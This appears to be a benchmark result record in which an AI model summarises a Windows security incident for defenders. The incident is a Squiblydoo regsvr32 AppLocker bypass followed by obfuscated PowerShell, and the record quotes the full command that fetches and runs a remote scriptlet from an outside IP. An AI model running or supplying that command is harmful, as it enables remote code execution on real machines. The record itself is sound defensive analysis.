@@ -1,0 +1,19 @@
+{
+ "id": "SDWIN-200721232741",
+ "prompt": "P0",
+ "model": "gemini-3.5-flash-lite",
+ "run": 1,
+ "summary": "**Incident Summary:**\n\nAn incident was detected on host `WORKSTATION5.mordor.local` involving user `MORDOR\\pgustavo`, exhibiting classic Living off the Land (LotL) and fileless malware execution patterns. \n\n**Key Observations:**\n1. **Regsvr32 Execution:** At `03:27:53`, `regsvr32.exe` was spawned via PowerShell (`powershell.exe`) to execute a remote scriptlet (`.sct`) hosted externally:\n   `regsvr32.exe /s /n /u /i:http://10.10.10.5:8444/launcher.sct scrobj.dll`\n2. **PowerShell Payload:** Immediately following the `regsvr32` activity (at `03:27:54`), a heavily obfuscated PowerShell command (`-enc ...`) was executed with hidden window (`-w 1`) and STA threading flags, spawning a child `conhost.exe` process.\n3. **Artifacts & DLL Loads:** Multiple system DLLs and defense-evasion indicators (such as AMSI and Windows Defender module loads) were observed during the execution chain.\n\n**Assessment:**\nThis activity represents a suspected initial access or post-exploitation stage utilizing Squiblydoo (Regsvr32 AppLocker bypass) to download and execute malicious scriptlets, followed by obfuscated PowerShell command execution. \n\n**Recommended Action:**\n- Isolate `WORKSTATION5.mordor.local` from the network.\n- Analyze the IP `10.10.10.5` and the retrieved `launcher.sct` payload.\n- Review PowerShell script block logs for the decoded contents of the Base64-encoded command.",
+ "input_tokens": 35457,
+ "output_tokens": 381,
+ "seconds": 2.8,
+ "provider": "gemini",
+ "seed": 1,
+ "max_output_tokens": 16384,
+ "num_ctx": null,
+ "context_full": false,
+ "done_reason": "STOP",
+ "reasoning_tokens": null,
+ "resolved_model": "gemini-3.5-flash-lite",
+ "params_dropped": []
+}
